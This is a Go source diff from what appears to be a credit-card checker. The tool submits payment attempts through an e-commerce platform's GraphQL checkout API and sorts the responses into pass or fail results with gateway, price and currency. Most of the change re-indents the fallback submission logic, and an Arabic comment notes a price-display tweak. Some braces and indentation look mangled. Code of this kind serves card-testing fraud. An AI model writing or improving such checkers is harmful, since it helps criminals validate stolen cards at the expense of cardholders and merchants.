-								v["amount"] = fbTax
-							}
+				}
+				if fTax, ok := inp["taxes"].(map[string]interface{}); ok {
+					if pt, ok := fTax["proposedTotalAmount"].(map[string]interface{}); ok {
+						if v, ok := pt["value"].(map[string]interface{}); ok {
+							v["amount"] = fbTax
 						}
 					}
 				}
-				fbsd := map[string]interface{}{"id": opIDSubmitForCompletion, "variables": fbsv, "operationName": "SubmitForCompletion"}
-				_, fbst, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "SubmitForCompletion"}, gqlHeaders, fbsd)
-				if fbst != "" {
-					var fbj2 map[string]interface{}
-					if json.Unmarshal([]byte(fbst), &fbj2) == nil {
-						if fbr := navMap(fbj2, "data", "submitForCompletion"); fbr != nil {
-							fbt := fmt.Sprintf("%v", fbr["__typename"])
-							if fbt == "SubmitSuccess" || fbt == "SubmitAlreadyAccepted" || fbt == "SubmittedForCompletion" || fbt == "SubmitSuccessWithReceipt" {
-								return evalRetrySubmit(fbr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
-							} else if fbt == "SubmitFailed" {
-								return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", fbr["reason"])), gateway, totalPrice, currency}
-							} else if fbt == "SubmitRejected" {
-								fberrs := navSlice(fbr, "errors")
-								if len(fberrs) > 0 {
-									if fbem, ok := fberrs[0].(map[string]interface{}); ok {
-										fbc := fmt.Sprintf("%v", fbem["code"])
-										fblm := fmt.Sprintf("%v", fbem["localizedMessage"])
-										if fbc != "" && fbc != "<nil>" {
-											return CheckResult{false, sanitizeMsg(extractCleanResponse(fbc)), gateway, totalPrice, currency}
-										}
-										return CheckResult{false, sanitizeMsg(extractCleanResponse(fblm)), gateway, totalPrice, currency}
+			}
+			fbsd := map[string]interface{}{"id": opIDSubmitForCompletion, "variables": fbsv, "operationName": "SubmitForCompletion"}
+			_, fbst, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "SubmitForCompletion"}, gqlHeaders, fbsd)
+			if fbst != "" {
+				var fbj2 map[string]interface{}
+				if json.Unmarshal([]byte(fbst), &fbj2) == nil {
+					if fbr := navMap(fbj2, "data", "submitForCompletion"); fbr != nil {
+						fbt := fmt.Sprintf("%v", fbr["__typename"])
+						if fbt == "SubmitSuccess" || fbt == "SubmitAlreadyAccepted" || fbt == "SubmittedForCompletion" || fbt == "SubmitSuccessWithReceipt" {
+							return evalRetrySubmit(fbr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
+						} else if fbt == "SubmitFailed" {
+							return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", fbr["reason"])), gateway, totalPrice, currency}
+						} else if fbt == "SubmitRejected" {
+							fberrs := navSlice(fbr, "errors")
+							if len(fberrs) > 0 {
+								if fbem, ok := fberrs[0].(map[string]interface{}); ok {
+									fbc := fmt.Sprintf("%v", fbem["code"])
+									fblm := fmt.Sprintf("%v", fbem["localizedMessage"])
+									if fbc != "" && fbc != "<nil>" {
+										return CheckResult{false, sanitizeMsg(extractCleanResponse(fbc)), gateway, totalPrice, currency}
 									}
+									return CheckResult{false, sanitizeMsg(extractCleanResponse(fblm)), gateway, totalPrice, currency}
 								}
 							}
 						}
 					}
 				}
-				return CheckResult{false, "DELIVERY_ADDRESS", gateway, totalPrice, currency}
+			}
+							return CheckResult{false, "DELIVERY_ADDRESS", gateway, totalPrice, currency}
 			}
 
 			isMissingSession := strings.Contains(combinedLower, "missing credit card session") ||
@@ -3285,8 +3317,9 @@ func jsonResp(w http.ResponseWriter, code int, v interface{}) {
 
 func buildResult(ccRaw string, res CheckResult, elapsed string, site string) map[string]string {
 	priceStr := res.Price
-	if priceStr == "" || priceStr == "0.00" {
-		priceStr = "?"
+	// ✅ التعديل: إظهار السعر بدلاً من تحويله إلى علامة استفهام
+	if priceStr == "" {
+		priceStr = "0.00"
 	}
 	currStr := res.Currency
 	if currStr == "" {
